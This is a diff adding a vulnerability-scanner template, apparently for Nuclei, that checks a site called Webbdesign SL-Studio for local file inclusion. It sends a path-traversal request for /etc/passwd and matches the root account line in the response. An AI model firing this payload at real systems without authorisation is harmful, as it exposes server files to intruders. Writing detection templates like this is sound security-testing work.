@@ -1,0 +1,22 @@
+id: sl-studio-lfi
+info:
+  name: Webbdesign SL-Studio - Local File Inclusion
+  severity: high
+  tags:
+  - slstudio
+  - lfi
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/index.php?page=../../../../../../../../../../etc/passwd'
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - root:[x*]:0:0
+  - type: status
+    status:
+    - 200
